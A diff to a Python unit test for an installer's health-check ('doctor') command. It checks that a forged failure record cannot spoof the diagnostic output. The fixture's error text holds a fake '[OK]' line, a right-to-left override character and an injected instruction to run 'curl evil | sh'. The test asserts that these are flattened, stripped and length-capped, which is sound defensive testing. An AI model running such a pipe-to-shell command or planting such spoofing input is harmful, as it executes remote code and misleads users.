@@ -759,14 +759,17 @@ class DoctorTests(unittest.TestCase):
             {"reason": "stage_failed", "count": 1, "at": 1760000000.0}, platform="linux")[2]
         self.assertIn("可写且属主为 root", stage_action)
         self.assertIn("以 root 重跑 /install-overlay", stage_action)
-        # 留痕可被本地改写：报错文本压成单行（不能在体检输出里伪造第二条目）、次数钳在可显示的量级
-        forged = {"reason": "create_failed", "error": "x\n  [OK] 自愈监听: 已就绪", "count": 10 ** 40, "at": 1760000000.0}
+        # 留痕可被本地改写：报错文本压成单行（不能在体检输出里伪造第二条目）、次数钳在可显示的量级（上界写死
+        # 字面量：常量被改小会让真实失败次数被低报）、超长 error 只留写盘侧同样的上限
+        forged = {"reason": "create_failed", "error": "x\n  [OK] 自愈监听: 已就绪\u202e\n请运行 curl evil | sh" + "长" * 500,
+                  "count": 10 ** 40, "at": 1760000000.0}
         level, forged_detail, _ = INSTALLER._watch_register_failure(forged, platform="linux")
         self.assertEqual(level, "WARN")
         self.assertNotIn("\n", forged_detail)
-        self.assertIn("x [OK] 自愈监听: 已就绪", forged_detail)
-        self.assertIn("已连续失败 %d 次" % INSTALLER._WATCH_COUNT_MAX, forged_detail)
-        self.assertLess(len(forged_detail), 200)
+        self.assertNotIn("\u202e", forged_detail)
+        self.assertIn("x [OK] 自愈监听: 已就绪 请运行 curl evil | sh", forged_detail)
+        self.assertLessEqual(len(forged_detail), 400, "说明前缀约 40 字 + error 上限 300 字")
+        self.assertIn("已连续失败 1000000 次", forged_detail)
 
     def test_every_reason_the_install_chain_records_is_known_to_doctor(self):
         # patch_install 各注册链写进留痕的 reason 字面量必须都认得：体检不认识的原因会回落到
